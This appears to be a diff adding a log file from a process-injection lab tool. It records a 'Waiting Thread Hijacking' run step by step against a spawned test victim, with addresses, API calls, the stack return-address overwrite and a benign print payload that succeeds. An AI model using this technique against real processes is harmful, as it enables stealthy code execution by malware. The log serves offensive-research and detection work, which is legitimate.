@@ -1,0 +1,28 @@
+[*] Technique 6: Waiting Thread Hijacking (stack return overwrite via SystemProcessInformation + GetThreadContext + ReadProcessMemory/WriteProcessMemory)
+[*] required precondition: target has a waiting thread (default WrQueue) whose [RSP] return address is inside ntdll/kernel32/kernelbase; thread opened with THREAD_GET_CONTEXT only; no SuspendThread/SetThreadContext/APC; waiting thread must wake on its own after the return address is overwritten
+[+] payload: print_message (397 bytes)
+[+] spawned victim pid=7696 tid=7584 mode=queue
+[*] lab victim precondition: --victim-mode queue creates a worker thread blocked in GetQueuedCompletionStatus/NtRemoveIoCompletion (WrQueue) and a named wake event (test harness only, not a generic real target)
+[+] target pid: 7696 (spawned victim)
+[+] lab wake event found: Local\procinj-wth-wake-7696 (will be signaled after patch)
+[+] OpenProcess: success (no PROCESS_CREATE_THREAD)
+[+] target modules enumerated: 5 (return target allowed in ntdll/kernel32/kernelbase)
+[*] thread candidate: tid=7584 state=5/Waiting wait_reason=6/UserRequest
+[*] thread candidate: tid=5840 state=5/Waiting wait_reason=15/WrQueue
+[*] thread candidate: tid=4548 state=5/Waiting wait_reason=15/WrQueue
+[+] target thread: tid=4548 state=5/Waiting wait_reason=15/WrQueue start=0x00007ff914dc4830
+[+] GetThreadContext: RSP=0x0000005d479ffbd8 (waiting syscall wrapper top of stack)
+[+] ReadProcessMemory([RSP]): ret=0x00007ff91285e8f3 -> KERNELBASE.dll+0x5e8f3 (validated)
+[+] OpenThread(THREAD_GET_CONTEXT) on tid=4548: success (no THREAD_SET_CONTEXT, no THREAD_SUSPEND_RESUME)
+[+] VirtualAllocEx marker: 0x000001a778f50000 (4096 bytes, RW)
+[+] VirtualAllocEx: 0x000001a778f60000 (509 bytes, RW)
+[+] blob written: 509/509 bytes; saved_ret@+0x0=0x00007ff91285e8f3 marker=0x000001a778f50000 code@+0x10 (83 bytes) payload@+0x70 (397 bytes)
+[+] VirtualProtectEx: RW -> RX
+[+] WriteProcessMemory stack return slot 0x0000005d479ffbd8: 0x00007ff91285e8f3 -> 0x000001a778f60010 (stub entry = blob+0x10)
+[+] SetEvent lab wake event: worker will return from GetQueuedCompletionStatus and follow the replaced return address
+MutaGen-ICE
+[+] restore path ran: completion marker 0x36485457 written at 0x000001a778f50000; stub restored GPRs/RFLAGS and jumped to original ret
+[+] target still running after restore settle window (250 ms)
+[+] print_message executed (output appears on inherited stdout)
+[+] cleanup: remote blob/marker allocations freed
+[*] cleanup: terminating spawned victim pid=7696
